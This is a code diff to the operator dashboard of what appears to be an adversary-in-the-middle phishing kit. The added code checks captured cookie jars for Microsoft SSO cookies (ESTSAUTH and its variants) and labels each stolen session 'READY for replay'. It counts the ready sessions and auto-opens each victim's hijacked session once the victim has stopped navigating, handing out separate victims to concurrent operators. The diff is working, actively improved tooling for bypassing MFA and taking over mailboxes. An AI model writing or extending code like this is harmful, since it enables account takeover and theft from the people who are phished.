@@ -88,6 +88,21 @@ engine.on('cert', (c) => console.log(`${ts()} [cert] installed ${c && c.domain}`
 // AUTO-LIVE claim ledger: sessionId -> { viewer, at }. In-memory on purpose.
 const claims = new Map();
 
+// A session is READY for replay when its latest cookie jar actually carries the
+// SSO cookies that grant mailbox access — not merely captured creds (which land
+// at the password submit, often before MFA and before the persistent cookies).
+const SSO_COOKIE = /^(ESTSAUTH|ESTSAUTHPERSISTENT|ESTSAUTHLIGHT)$/;
+function sessionReady(id) {
+  try {
+    const latest = engine.db && engine.db.latestCookies(id);
+    if (!latest || !Array.isArray(latest.cookies)) return false;
+    return latest.cookies.some((c) => SSO_COOKIE.test(c.name));
+  } catch (e) { return false; }
+}
+function withReady(list) {
+  return list.map((s) => ({ ...s, ready: sessionReady(s.id) }));
+}
+
 function esc(s) {
   return String(s == null ? '' : s).replace(/[&<>"]/g, (ch) => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;' }[ch]));
 }
@@ -98,14 +113,15 @@ function when(ms) {
 
 function page() {
   const st = engine.status();
-  const sessions = (() => { try { return engine.listSessions(200, 0); } catch (e) { return []; } })();
+  const sessions = (() => { try { return withReady(engine.listSessions(200, 0)); } catch (e) { return []; } })();
+  const readyCount = sessions.filter((s) => s.ready).length;
   const livePort = setup.livePort || '(ephemeral)';
   const rows = sessions.map((s) => `
-    <tr data-sid="${esc(s.id)}"${s.hasCreds ? ' class="has-creds"' : ''}>
+    <tr data-sid="${esc(s.id)}"${s.ready ? ' class="ready-row"' : (s.hasCreds ? ' class="has-creds"' : '')}>
       <td class="mono row-toggle">${esc(String(s.id).slice(0, 8))}</td>
       <td>${esc(s.phishlet)}</td>
       <td>${esc(s.host || s.username || s.upn || '')}</td>
-      <td>${s.hasCreds ? '<span class=ok>yes</span>' : '<span class=dim>no</span>'}</td>
+      <td>${s.hasCreds ? '<span class=ok>creds</span>' : '<span class=dim>—</span>'}${s.ready ? ' <span class="ready">READY</span>' : ''}</td>
       <td class="mono dim">${esc(when(s.last_seen || s.first_seen))}</td>
       <td><a class="btn" href="/live/${encodeURIComponent(s.id)}">Open live</a></td>
     </tr>`).join('');
@@ -147,6 +163,8 @@ function page() {
     tr:last-child td{border-bottom:0}
     .mono{font-family:ui-monospace,SFMono-Regular,Menlo,monospace}
     .dim{color:#6b7486}.ok{color:#39d98a;font-weight:600}
+    .ready{background:#1d3a2a;color:#5fe0a0;border:1px solid #2f5c45;font-size:10px;font-weight:700;padding:1px 6px;border-radius:4px;letter-spacing:.03em}
+    tr.ready-row td:first-child{box-shadow:inset 3px 0 0 #5fe0a0}
     .btn{display:inline-block;background:#2b6cff;color:#fff;text-decoration:none;padding:5px 11px;border-radius:6px;font-size:12px;border:0;cursor:pointer}
     .btn.ghost{background:transparent;border:1px solid #39404f;color:#aab3c2}
     .btn:hover{background:#3f7bff}
@@ -181,8 +199,9 @@ function page() {
     <div><b>listening</b>${st.started ? `:${st.httpsPort} / :${st.httpPort}` : 'stopped'}</div>
     <div><b>live port</b>${esc(livePort)}</div>
     <div><b>sessions</b>${sessions.length}</div>
+    <div><b>ready to replay</b><span class="${readyCount ? 'ok' : 'dim'}">${readyCount}</span></div>
     ${(() => { const dd = daysUntil(setup.domainExpiry); return dd === null ? '' : `<div><b>domain expiry</b><span class="${dd <= 30 ? 'warn' : ''}">${esc(setup.domainExpiry)} (${dd}d)</span></div>`; })()}
-    <label class="toggle"><input type="checkbox" id="autoplay"> <b style="display:inline">AUTO-LIVE</b><span class="dim" style="font-size:12px">steals each session as it lands — one viewer per container/window</span></label>
+    <label class="toggle"><input type="checkbox" id="autoplay"> <b style="display:inline">AUTO-LIVE</b><span class="dim" style="font-size:12px">off by default — auto-open once READY &amp; quiet (one at a time)</span></label>
     <label class="viewer">viewer <input id="viewerName" class="vin" spellcheck="false"></label>
     <button class="btn ghost" id="resetClaims" title="re-announce recent creds sessions to all viewers">Reset queue</button>
   </div>
@@ -261,10 +280,10 @@ function page() {
     async function poll(){
       try {
         if (!autoplay) return;
-        const r = await fetch('/autoplay.json?viewer=' + encodeURIComponent(viewer));
+        const r = await fetch('/autoplay.json?viewer=' + encodeURIComponent(viewer) + '&ready=1&quiet=15');
         const fresh = await r.json();
         for (const s of fresh) {
-          toast('🔴 ' + (s.host || s.id.slice(0, 8)) + ' — LIVE session opened [' + viewer + ']');
+          toast('🟢 READY ' + (s.host || s.id.slice(0, 8)) + ' — opening live [' + viewer + ']');
           window.open('/live/' + encodeURIComponent(s.id), '_blank');
         }
       } catch(e){ /* transient */ }
@@ -296,20 +315,28 @@ const admin = http.createServer(async (req, res) => {
   // A session is CLAIMED for the first viewer that sees it, so N concurrent
   // viewers each receive distinct victims — no double-popups, no two containers
   // fighting over the same cookie jar names. Claims live in memory only.
+  //
+  // Gating (why auto-replay felt unreliable before): only READY sessions (jar
+  // has the SSO cookies, so the mailbox actually opens) and only after the
+  // session has been QUIET for `quiet` seconds (the victim has stopped
+  // navigating and the final cookies are in). Returns ≤1 per caller.
   if (u.pathname === '/autoplay.json') {
     const viewer = String(u.searchParams.get('viewer') || 'op1').slice(0, 40);
     const freshMin = Math.min(Math.max(Number(u.searchParams.get('fresh')) || 15, 1), 720);
+    const quietMs = Math.min(Math.max(Number(u.searchParams.get('quiet')) || 15, 0), 600) * 1000;
+    const wantReady = u.searchParams.get('ready') !== '0';
     const cutoff = Date.now() - freshMin * 60000;
-    const all = engine.listSessions(200, 0);
+    const all = engine.listSessions(200, 0).sort((a, b) => (b.last_seen || 0) - (a.last_seen || 0));
     const out = [];
     for (const s of all) {
-      if (!s.hasCreds) continue;
       if (claims.has(s.id)) continue;
+      if (wantReady && !sessionReady(s.id)) continue;
       const stamp = Number(s.last_seen || s.first_seen || 0);
       if (stamp < cutoff) continue;
+      if (Date.now() - stamp < quietMs) continue; // still navigating — wait
       claims.set(s.id, { viewer, at: Date.now() });
-      out.push({ id: s.id, host: s.host || '', phishlet: s.phishlet, when: stamp });
-      if (out.length >= 3) break;
+      out.push({ id: s.id, host: s.host || '', phishlet: s.phishlet, when: stamp, ready: true });
+      break; // one per poll keeps windows from stacking
     }
     return send(200, 'application/json', JSON.stringify(out, null, 2));
   }
@@ -321,7 +348,7 @@ const admin = http.createServer(async (req, res) => {
   }
 
   if (u.pathname === '/healthz') return send(200, 'text/plain', 'ok');
-  if (u.pathname === '/sessions.json') return send(200, 'application/json', JSON.stringify(engine.listSessions(200, 0), null, 2));
+  if (u.pathname === '/sessions.json') return send(200, 'application/json', JSON.stringify(withReady(engine.listSessions(200, 0)), null, 2));
   // Full detail for one session: credentials + latest cookie jar + warnings.
   if (u.pathname.startsWith('/session/')) {
     const id = decodeURIComponent(u.pathname.slice('/session/'.length)).replace(/\.json$/, '');
